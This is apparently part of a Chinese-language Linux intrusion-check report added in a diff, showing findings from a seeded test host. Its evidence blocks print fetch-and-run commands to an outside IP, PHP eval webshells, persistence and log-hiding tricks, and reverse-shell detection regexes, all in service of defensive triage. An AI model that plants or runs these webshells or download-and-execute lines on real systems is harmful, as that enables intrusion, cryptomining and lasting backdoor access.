+    <div class="mod-body">
+      <article class="finding sev-HIGH" id="f-PRO-001" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">PRO-001</span><span class="f-title">进程命令行命中高危特征（反弹 Shell / 挖矿 / 下载后执行）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>15615 root     /tmp/xmrig 600</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>立即确认进程归属与父子关系（ps -ef --forest，或 pstree -p &lt;PID&gt;）；保留现场（/proc/&lt;PID&gt;/exe、cmdline、cwd、网络连接），随后终止进程、封禁外联 IP 并排查入口。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-PRO-002" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">PRO-002</span><span class="f-title">发现运行在临时目录（/tmp、/var/tmp、/dev/shm）的可执行进程</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>PID=15615  EXE=/tmp/xmrig  CMD=/tmp/xmrig 600 </pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>正常业务进程不应从临时目录运行；请立即提取样本（cp /proc/&lt;PID&gt;/exe）、留存证据并终止进程，追踪其落地方式。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="NET">
+    <div class="module-head">
+      <span class="mod-chip">NET</span>
+      <h3>网络连接与端口</h3>
+      <span class="mod-sub">监听端口、外联连接、hosts/DNS、防火墙与 NAT 规则</span>
+      <span class="mod-badges"><span class="mini h">高危 1</span><span class="mini m">中危 1</span><span class="mini l">低危 1</span><span class="mini i">提示 1</span></span>
+    </div>
+    <div class="mod-body">
+      <article class="finding sev-HIGH" id="f-NET-003" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">NET-003</span><span class="f-title">解释器或网络工具进程直接监听端口</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>tcp 0.0.0.0:4444  进程=python3/15609</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>bash/python/perl/nc 等进程监听端口通常是反弹 Shell 或后门的典型特征；请立即保留现场并终止进程，排查启动方式。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-NET-002" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">NET-002</span><span class="f-title">监听端口命中常见后门/远控端口</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>tcp 0.0.0.0:4444  进程=python3/15609</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实对应服务是否为已知业务；如非业务，立即确认所属进程并终止，排查是否为反弹 Shell、远控木马或代理工具。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-LOW" id="f-NET-004" data-sev="LOW">
+        <div class="f-head"><span class="badge b-low">低危</span><span class="f-id">NET-004</span><span class="f-title">未检测到有效的主机防火墙规则</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>firewalld/ufw 未处于 active 状态，iptables filter 表无自定义规则。</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>建议启用主机防火墙（firewalld/ufw/iptables）并仅放行必要业务端口与可信来源。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-INFO" id="f-NET-001" data-sev="INFO">
+        <div class="f-head"><span class="badge b-info">提示</span><span class="f-id">NET-001</span><span class="f-title">对外监听端口清单（共 22 条监听）</span></div>
+        <div class="f-body">
+          <div class="f-label">说明与证据</div>
+          <pre>tcp 0.0.0.0 4444  python3/15609
+tcp * 10901  runtime-agent/2
+tcp * 10900  runtime-agent/2
+tcp * 8080  caddy/31</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>请逐项确认监听端口与业务用途匹配；非业务端口应关闭，新增或陌生端口重点核查所属进程。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="PER">
+    <div class="module-head">
+      <span class="mod-chip">PER</span>
+      <h3>持久化与自启动</h3>
+      <span class="mod-sub">crontab、at、systemd、init 脚本、Shell 启动文件、udev 规则</span>
+      <span class="mod-badges"><span class="mini h">高危 3</span><span class="mini m">中危 5</span></span>
+    </div>
+    <div class="mod-body">
+      <article class="finding sev-HIGH" id="f-PER-001" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">PER-001</span><span class="f-title">计划任务/定时脚本包含可疑下载执行特征</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/etc/cron.d/zz-evil]
+1:* * * * * root curl -fsSL http://47.100.1.2/x.sh | bash</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>立即核查对应计划任务与脚本内容并确认来源；非授权任务应删除，同时排查写入者及执行记录（cron 日志）。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-PER-003" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">PER-003</span><span class="f-title">systemd 服务 ExecStart 包含可疑下载执行/临时目录命令</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/systemd/system/zz-evil.service:4:ExecStart=/tmp/xmrig --donate-level 1</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>立即核查对应服务单元来源与启用时间（systemctl cat &lt;unit&gt;；systemctl list-unit-files | grep enabled）；非授权服务应停止、禁用并删除。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-PER-006" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">PER-006</span><span class="f-title">Shell 启动脚本包含可疑下载执行/反弹 Shell/预加载特征</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/etc/profile.d/zz-evil.sh]
+3:curl -fsSL http://47.100.1.2/p.sh | bash</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>此类文件会在用户登录时自动执行，是常见的持久化位置；请立即还原被篡改内容，并排查登录来源与后续操作。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-PER-002" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">PER-002</span><span class="f-title">计划任务文件在近 7 天内被修改</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/cron.d/zz-evil                                     修改时间: 2026-12-16 17:53:05</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为正常运维新增/调整的定时任务；重点检查任务内容是否包含下载执行、反弹 Shell 或写入公钥等行为。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-PER-004" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">PER-004</span><span class="f-title">systemd 服务 ExecStart 指向非标准路径（/root、/home、/var/www 等）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/systemd/system/zz-evil.service:4:ExecStart=/tmp/xmrig --donate-level 1</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实该服务是否为正规业务自建服务；否则检查对应可执行文件与服务的创建时间，判断是否被植入持久化后门。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-PER-005" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">PER-005</span><span class="f-title">systemd 单元文件在近 7 天内被修改</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/systemd/system/zz-evil.service</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为正常软件安装或运维变更；重点检查新增单元是否设置了开机自启（systemctl is-enabled &lt;unit&gt;）。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-PER-007" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">PER-007</span><span class="f-title">Shell 启动脚本存在命令别名篡改或历史记录禁用痕迹</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/etc/profile.d/zz-evil.sh]
+1:alias ps='ps aux | grep -v zz'
+2:export HISTFILE=/dev/null</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>篡改 ls/ps/ss 等别名或禁用 HISTFILE 常用于隐藏行踪；请核实并恢复默认配置。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-PER-008" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">PER-008</span><span class="f-title">Shell 启动脚本在近 7 天内被修改</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/etc/profile.d/zz-evil.sh                     修改时间: 2026-12-16 17:53:05
+/root/.bashrc                                 修改时间: 2026-12-16 17:34:45</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为正常环境变量调整；若为用户目录下的 rc 文件被修改，请重点确认是否被植入后门。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="FILE">
+    <div class="module-head">
+      <span class="mod-chip">FILE</span>
+      <h3>文件系统与 Webshell</h3>
+      <span class="mod-sub">近期变更文件、完整性校验、临时目录、SUID、权限、隐藏文件、Webshell</span>
+      <span class="mod-badges"><span class="mini h">高危 5</span><span class="mini m">中危 7</span><span class="mini l">低危 2</span><span class="mini i">提示 1</span></span>
+    </div>
+    <div class="mod-body">
+      <article class="finding sev-HIGH" id="f-FILE-002" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">FILE-002</span><span class="f-title">临时目录发现 ELF 可执行文件（疑似恶意样本落地）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>-rw-r--r-- root 4484680  /tmp/.5ff7a7f60a7d933f-00000000.so
+-rwxr-xr-x root 35336  /tmp/xmrig
+-rwsr-xr-x root 1396520  /tmp/.bash_suid</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>正常系统不会在 /tmp、/var/tmp、/dev/shm 存放 ELF 程序；请立即计算哈希并提取样本（cp 后 chmod 000 隔离），结合创建时间排查写入进程与来源。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-FILE-003" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">FILE-003</span><span class="f-title">临时目录中的脚本/文件内容命中可疑命令特征</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/tmp/acc.sh]
+531:  HIGHPAT='bash -i.*(/dev/tcp|/dev/udp)|/dev/(tcp|udp)/[0-9a-zA-Z]|(^|/)(nc|ncat|netcat)[[:space:]].*( -e | -c |--exec)|socat.*(exec:|EXEC:)|mkfifo.*(nc|ncat|/tmp|/dev/shm)|(python|perl|ruby|php)[0-9.]*[[:space:]].*(
+532:  SHMPAT='(^|/)(sh|bash|dash|python[0-9.]*|perl|php)[[:space:]]+[^ ]*/dev/shm/'
+585:      /tmp/*|/var/tmp/*|/dev/shm/*)
+[/tmp/.hidden_payload]
+2:curl -fsSL http://47.100.1.2/bot.sh | bash
+[/tmp/setup.log]
+7:+ printf '%s\n' '* * * * * root curl -fsSL http://47.100.1.2/x.sh | bash'
+9:+ chmod +x /tmp/xmrig
+18:+ chmod 4755 /tmp/.bash_suid</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>疑似攻击落地脚本（下载执行、反弹 Shell、写入公钥等）；请提取样本并排查执行记录与网络连接。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-FILE-005" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">FILE-005</span><span class="f-title">发现高危 SUID/SGID 文件（位于可写/临时目录，或为 shell/常见工具副本）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>4755  root     /tmp/.bash_suid</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>SUID 提权后门典型特征；请立即备份样本、检查属主与修改时间（stat），在确认影响前谨慎移除 SUID 位（chmod u-s / g-s）并排查植入来源。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-FILE-008" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">FILE-008</span><span class="f-title">关键系统文件/目录权限过宽（组或其他用户可写）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>关键文件：无
+/etc 目录：无
+/etc 下其他用户可写文件：
+/etc/zz_ww_file</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>立即收紧权限（chmod o-w / chmod go-w），检查文件是否已被篡改（rpm -Vf / dpkg -V 或比对备份），非 root 可写系统配置是典型的本地提权途径。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-FILE-012" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">FILE-012</span><span class="f-title">Webshell 高危特征命中（4 个文件，最多展示 30 个）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/var/www/html/cmd.php]
+1:&lt;?php $k="e45e329feb5d925b"; eval(base64_decode($_POST["pass"])); ?&gt;
+[/var/www/html/uploads/shell.php]
+1:&lt;?php @eval($_POST["cmd"]); ?&gt;</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>立即隔离对应文件（备份后移出 Web 目录或阻断访问），比对源码确认是否为恶意文件；结合 Web 访问日志确认访问来源与时间，并排查同目录其他文件及数据库、上传功能的利用入口。注意：本项为文件特征检测，Java/内存马等无文件形态需结合中间件日志与内存排查。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-FILE-004" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">FILE-004</span><span class="f-title">临时目录存在具有可执行权限的文件</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>-rwxrwxrwx root 0  /tmp/uv-326be3c07da57384.lock
+-rwxrwxrwx root 0  /tmp/uv-5117a8cdc2a02a18.lock
+-rwxrwxrwx root 0  /tmp/uv-9fa5c06820a71143.lock</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>确认这些文件是否为运维临时脚本；非本人文件建议提取样本后清理，并检查是否被加入计划任务或自启动。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-FILE-006" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">FILE-006</span><span class="f-title">SUID/SGID 文件在近 7 天内被修改</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>4755  root     修改时间: 2026-12-16 17:53:05  /tmp/.bash_suid</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为合法的软件升级；若非升级所致，重点检查该文件是否为后门或被篡改的提权程序。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-FILE-009" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">FILE-009</span><span class="f-title">Web/业务目录存在其他用户可写文件，请确认</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/opt/fnm/node-versions/v20.20.2/installation/CHANGELOG.md
+/opt/fnm/node-versions/v20.20.2/installation/LICENSE
+/opt/fnm/node-versions/v20.20.2/installation/README.md
+/opt/fnm/node-versions/v20.20.2/installation/bin/node
+/opt/fnm/node-versions/v20.20.2/installation/include/node/common.gypi
+/opt/fnm/node-versions/v20.20.2/installation/include/node/config.gypi
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/allocation.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/common.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/cross-thread-persistent.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/custom-space.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/default-platform.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/ephemeron-pair.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/explicit-management.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/garbage-collected.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/heap-consistency.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/heap-handle.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/heap-state.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/heap-statistics.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/heap.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/api-constants.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/atomic-entry-flag.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/base-page-handle.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/caged-heap-local-data.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/caged-heap.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/compiler-specific.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/finalizer-trait.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/gc-info.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/logging.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/member-storage.h
+/opt/fnm/node-versions/v20.20.2/installation/include/node/cppgc/internal/name-trait.h</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>Web 目录或业务目录可被任意用户写入，可能被 Web 服务账号利用植入 Webshell；建议收紧为最小权限。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-FILE-011" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">FILE-011</span><span class="f-title">临时目录存在隐藏文件/目录</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/tmp/.5ff7a7f60a7d933f-00000000.so
+/tmp/mcp-final-build-home/.config
+/tmp/.bash_suid
+/tmp/.hidden_payload</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>攻击者常用 . 开头命名隐藏样本与工具；请逐一核实并提取样本后清理。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-FILE-013" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">FILE-013</span><span class="f-title">Web 脚本包含敏感函数调用（2 个文件，需人工确认）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/var/www/html/uploads/shell.php</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>上述文件包含 eval/命令执行/Base64 解码等敏感调用，可能为正常业务代码或框架组件，也可能是 Webshell；请结合文件修改时间、业务归属与访问日志逐一核实。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-FILE-014" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">FILE-014</span><span class="f-title">Web 目录存在敏感文件名的脚本文件</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/var/www/html/cmd.php
+/var/www/html/uploads/shell.php</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>确认是否为测试遗留或业务文件；非业务文件建议立即排查内容并清理，同时检查同目录是否还有其他可疑脚本。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-FILE-015" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">FILE-015</span><span class="f-title">上传/附件类目录存在可执行脚本文件</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/var/www/html/uploads/shell.php</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>上传目录出现 php/jsp/asp 等可执行脚本高度疑似 Webshell；请立即核实并清理，同时检查上传点是否限制文件类型与执行权限。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-LOW" id="f-FILE-001" data-sev="LOW">
+        <div class="f-head"><span class="badge b-low">低危</span><span class="f-id">FILE-001</span><span class="f-title">/etc 配置目录近 7 天存在 15 个变更文件</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>2026-12-16 17:53  root      98  /etc/profile.d/zz-evil.sh
+2026-12-16 17:53  root     695  /etc/shadow
+2026-12-16 17:53  root      56  /etc/cron.d/zz-evil
+2026-12-16 17:53  root      43  /etc/subuid
+2026-12-16 17:53  root      43  /etc/subgid
+2026-12-16 17:53  root    1292  /etc/passwd
+2026-12-16 17:53  root     124  /etc/systemd/system/zz-evil.service
+2026-12-16 17:53  root       0  /etc/zz_ww_file
+2026-12-16 17:53  root       0  /etc/ld.so.preload
+2026-12-16 17:34  root     833  /etc/hosts
+2026-12-16 17:34  root      69  /etc/resolv.conf
+2026-12-16 17:34  root      56  /etc/sudoers.d/user
+2026-12-16 17:34  root      55  /etc/hostname
+2026-12-16 17:34  root       3  /etc/browser/policies/managed/url_filter.json
+2026-12-16 17:34  root       3  /etc/browser/policies/managed/file_selection_dialogs.json</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>配置文件变更可能来自正常运维或软件升级，请结合变更单核实；重点关注账号、SSH、计划任务、服务配置相关文件。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-LOW" id="f-FILE-010" data-sev="LOW">
+        <div class="f-head"><span class="badge b-low">低危</span><span class="f-id">FILE-010</span><span class="f-title">根目录存在隐藏文件/目录</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/.aiorc.json</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为已知软件遗留（如 .dockerenv）；陌生隐藏目录建议查看其内容与创建时间。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-INFO" id="f-FILE-007" data-sev="INFO">
+        <div class="f-head"><span class="badge b-info">提示</span><span class="f-id">FILE-007</span><span class="f-title">SUID/SGID 文件清单（共 24 个）</span></div>
+        <div class="f-body">
+          <div class="f-label">说明与证据</div>
+          <pre>4755  root       /opt/browser/chrome-sandbox
+4755  root       /tmp/.bash_suid
+2755  root       /usr/bin/chage
+4755  root       /usr/bin/chfn
+4755  root       /usr/bin/chsh
+2755  root       /usr/bin/crontab
+2755  root       /usr/bin/expiry
+4755  root       /usr/bin/gpasswd
+4755  root       /usr/bin/mount
+4755  root       /usr/bin/newgrp
+4755  root       /usr/bin/passwd
+4755  root       /usr/bin/pkexec
+2755  root       /usr/bin/ssh-agent
+4755  root       /usr/bin/su
+4755  root       /usr/bin/sudo
+4755  root       /usr/bin/umount
+4754  root       /usr/lib/dbus-1.0/dbus-daemon-launch-helper
+4755  root       /usr/lib/openssh/ssh-keysign
+2755  root       /usr/lib/x86_64-linux-gnu/utempter/utempter
+4755  root       /usr/libexec/polkit-agent-helper-1
+2755  root       /usr/sbin/pam_extrausers_chkpwd
+2755  root       /usr/sbin/unix_chkpwd</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>请知悉主机上所有 SUID/SGID 程序；非业务必要的 SUID 位建议移除（chmod u-s / g-s）。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="RTK">
+    <div class="module-head">
+      <span class="mod-chip">RTK</span>
+      <h3>Rootkit 与后门痕迹</h3>
+      <span class="mod-sub">ld.so.preload 劫持、隐藏进程、/dev 异常文件</span>
+      <span class="mod-badges"><span class="mini h">高危 2</span></span>
+    </div>
+    <div class="mod-body">
+      <article class="finding sev-HIGH" id="f-RTK-001" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">RTK-001</span><span class="f-title">存在 /etc/ld.so.preload 动态库预加载文件（用户态 Rootkit 常见手法）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>-rw-r--r-- 1 root root 0 Dec 16 17:53 /etc/ld.so.preload
+内容: （空文件）</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>正常 Linux 主机不应存在该文件；请检查其列出的 .so 库是否可信，备份后移除该文件并排查写入来源；对应 .so 建议提取样本离线分析。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-RTK-002" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">RTK-002</span><span class="f-title">/dev 目录发现 ELF 可执行文件（疑似隐藏的恶意样本）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>/dev/.kworker_helper</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>/dev 下不应存放普通 ELF 文件；请提取样本并排查创建来源、关联进程与启动项。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="LOG">
+    <div class="module-head">
+      <span class="mod-chip">LOG</span>
+      <h3>日志与命令历史</h3>
+      <span class="mod-sub">日志完整性、SSH 认证日志、账号变更、cron 日志、命令历史</span>
+      <span class="mod-badges"><span class="mini h">高危 2</span><span class="mini m">中危 4</span><span class="mini l">低危 1</span><span class="mini i">提示 1</span></span>
+    </div>
+    <div class="mod-body">
+      <article class="finding sev-HIGH" id="f-LOG-002" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">LOG-002</span><span class="f-title">SSH 存在“多次登录失败后成功登录”的疑似爆破成功记录</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>来源 IP=47.100.1.2  失败 10 次后出现成功登录：
+  Dec 16 09:02:00 testhost sshd[1011]: Accepted password for root from 47.100.1.2 port 40011 ssh2</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>高度疑似口令被爆破成功；请立即核实对应账号与登录时间，冻结账号并重置强口令（同时更换该主机上其他相同口令）、清理可疑公钥与计划任务，封禁来源 IP 并排查该会话后续操作（历史命令、进程、外联）。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-HIGH" id="f-LOG-008" data-sev="HIGH">
+        <div class="f-head"><span class="badge b-high">高危</span><span class="f-id">LOG-008</span><span class="f-title">命令历史命中可疑特征：痕迹清理</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/root/.bash_history]
+7:history -c</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>命令历史是事后溯源的重要线索，但可能被清理或伪造；请结合登录记录、进程与网络日志交叉验证，并确认相关命令是否为授权运维操作。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-LOG-004" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">LOG-004</span><span class="f-title">系统日志发现账号/用户组变更记录</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>Dec 16 09:03:00 testhost useradd[1020]: new user: name=zzgameadmin, UID=0, GID=0, home=/home/zzgameadmin, shell=/bin/bash</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实是否为授权运维操作；若非授权，立即排查新增账号、组成员变更及提权记录。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-LOG-005" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">LOG-005</span><span class="f-title">sudo 日志中发现敏感命令执行记录</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>Dec 16 09:04:00 testhost sudo: zzgameadmin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/cat /etc/shadow</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>核实这些 sudo 操作是否经授权；敏感文件读取、权限修改、服务停止等行为可能为提权或清理痕迹，请结合对应用户与时间段排查。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-LOG-006" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">LOG-006</span><span class="f-title">命令历史命中可疑特征：下载执行</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/root/.bash_history]
+2:wget http://47.100.1.2/a.sh -O /tmp/a.sh</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>命令历史是事后溯源的重要线索，但可能被清理或伪造；请结合登录记录、进程与网络日志交叉验证，并确认相关命令是否为授权运维操作。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-MEDIUM" id="f-LOG-007" data-sev="MEDIUM">
+        <div class="f-head"><span class="badge b-med">中危</span><span class="f-id">LOG-007</span><span class="f-title">命令历史命中可疑特征：权限维持</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>[/root/.bash_history]
+5:echo "ssh-ed25519 AAAA..." &gt;&gt; /root/.ssh/authorized_keys
+6:crontab -e</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>命令历史是事后溯源的重要线索，但可能被清理或伪造；请结合登录记录、进程与网络日志交叉验证，并确认相关命令是否为授权运维操作。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-LOW" id="f-LOG-003" data-sev="LOW">
+        <div class="f-head"><span class="badge b-low">低危</span><span class="f-id">LOG-003</span><span class="f-title">存在 SSH 登录失败记录（共 10 条，Top 来源见详情）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>10     次  47.100.1.2</pre>
